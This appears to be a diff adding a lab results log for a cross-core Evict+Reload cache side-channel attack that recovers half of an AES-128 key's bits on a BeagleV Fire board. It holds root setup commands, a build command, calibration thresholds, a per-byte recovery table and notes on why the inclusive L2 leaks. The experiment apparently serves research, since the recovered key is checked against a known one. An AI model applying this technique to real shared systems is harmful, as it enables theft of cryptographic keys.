@@ -1,0 +1,48 @@
+Stage 2 HEADLINE — cross-core AES-128 round-1 key recovery (Evict+Reload)
+BeagleV Fire, 2026-12-09.  VICTIM core 1 (secret key) / ATTACKER core 0.
+Shared huge-page Te tables + surgical L2 eviction set (64 lines).
+
+Reserve huge pages:
+  sudo sh -c 'sync; echo 3 > /proc/sys/vm/drop_caches; echo 1 > /proc/sys/vm/compact_memory; echo 16 > /proc/sys/vm/nr_hugepages'
+Build & run:
+  gcc -O2 xcore_aes.c -o xcore_aes && ./xcore_aes
+
+----------------------------------------------------------------------
+calibration: L2-hit=28  DRAM=173  -> threshold=100 cycles
+attacking: VICTIM core 1 (secret key), ATTACKER core 0, shared L2 Evict+Reload...
+
+byte | table | recovered | actual | hot-rate | margin | ok
+-----+-------+-----------+--------+----------+--------+----
+   0 |  Te0  |    0xA    |  0xA   |  100.0%  |  +9.9% | OK
+   1 |  Te1  |    0x4    |  0x4   |  100.0%  |  +9.7% | OK
+   2 |  Te2  |    0xD    |  0xD   |  100.0%  |  +9.4% | OK
+   3 |  Te3  |    0x9    |  0x9   |   97.2%  |  +9.4% | OK
+   4 |  Te0  |    0x6    |  0x6   |  100.0%  |  +9.6% | OK
+   5 |  Te1  |    0xB    |  0xB   |  100.0%  |  +9.4% | OK
+   6 |  Te2  |    0x3    |  0x3   |  100.0%  |  +9.5% | OK
+   7 |  Te3  |    0xA    |  0xA   |   96.9%  |  +8.9% | OK
+   8 |  Te0  |    0x7    |  0x7   |  100.0%  |  +9.5% | OK
+   9 |  Te1  |    0x0    |  0x0   |  100.0%  |  +9.7% | OK
+  10 |  Te2  |    0x4    |  0x4   |  100.0%  |  +9.6% | OK
+  11 |  Te3  |    0xC    |  0xC   |   97.1%  |  +9.4% | OK
+  12 |  Te0  |    0x3    |  0x3   |  100.0%  |  +9.4% | OK
+  13 |  Te1  |    0x1    |  0x1   |  100.0%  | +10.0% | OK
+  14 |  Te2  |    0x8    |  0x8   |  100.0%  |  +9.4% | OK
+  15 |  Te3  |    0x6    |  0x6   |   97.1%  |  +8.5% | OK
+
+recovered top nibbles: A4D96B3A704C3186
+actual    top nibbles: A4D96B3A704C3186
+
+16 / 16 key-byte nibbles recovered ACROSS CORES  (64 of 128 key bits)
+time: 49.6 s
+----------------------------------------------------------------------
+
+Notes:
+- threshold 100 cyc sits in a clean ~145-cyc gap (L2-hit 28 vs DRAM 173); the
+  attack works only because the shared L2 is INCLUSIVE of L1D (victim's core-1
+  access is visible from core 0).
+- matching-nibble hot-rate 100% vs ~90% runner-up: the ~90% floor is rounds 2-10
+  touching the watched line anyway; the +9-10% margin is the isolated round-1
+  leak (index = plaintext XOR key). Statistical spike -> needs many samples.
+- Te3 bytes (3,7,11,15) at 97% not 100%: occasional 64-line-set eviction miss;
+  margins still ~+9%, every byte unambiguous.
